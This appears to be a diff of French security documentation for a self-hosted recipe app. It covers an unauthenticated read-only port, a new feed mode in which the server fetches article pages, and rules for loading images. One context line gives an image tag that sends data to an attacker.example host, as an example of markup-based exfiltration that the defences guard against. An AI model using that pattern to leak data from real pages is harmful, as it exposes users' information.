@@ -47,8 +47,11 @@ Son fonctionnement :
   connexion non plus, et `RECIPE_APP_API_KEY` ne la couvre pas : quiconque
   peut joindre le port peut lire toutes les recettes qu'elle peut choisir,
   notes comprises, et les télécharger (PDF, HTML, JSON; l'envoi du PDF par
-  courriel reste dans l'application). Elle est en `http://` seulement, et en
-  lecture seule.
+  courriel reste dans l'application). En mode Fils, elle montre aussi les
+  articles de la page Fils ni écartés ni ajoutés, et en lire un fait
+  chercher sa page par le serveur (seulement des adresses déjà dans les
+  fils, avec les protections du lecteur de liens). Elle est en `http://`
+  seulement, et en lecture seule : rien n'y marque un article comme vu.
 - **Les autres sites Web ne peuvent pas utiliser l'application par votre
   navigateur.**
   - Les requêtes doivent utiliser une adresse IP, `localhost`, ou un nom
@@ -71,10 +74,10 @@ Son fonctionnement :
     futur bogue qui laisserait entrer du balisage dans une page pourrait
     faire sortir des données dans l'adresse d'une image
     (`<img src="https://attacker.example/?d=…">`). Les scripts et les
-    connexions restent limités à l'application, aucun référent n'est
-    envoyé, et le port d'On mange quoi? garde la règle stricte. Le blogue
-    voit l'adresse de votre appareil quand la liste est affichée, sauf si
-    la liste des recettes est en titres. Les vignettes ne sont gardées que
+    connexions restent limités à l'application, et aucun référent n'est
+    envoyé. Le port d'On mange quoi? les permet aussi, pour son mode Fils.
+    Le blogue voit l'adresse de votre appareil quand la liste est
+    affichée, sauf si la liste des recettes est en titres. Les vignettes ne sont gardées que
     d'adresses `https://` au nom d'allure publique : pas d'adresse IP, de
     nom d'utilisateur, d'autre port, de `localhost`, de nom sans point ni
     de nom local (`.local`, `.lan`, `.home`, `.internal`, `.localhost`). Le
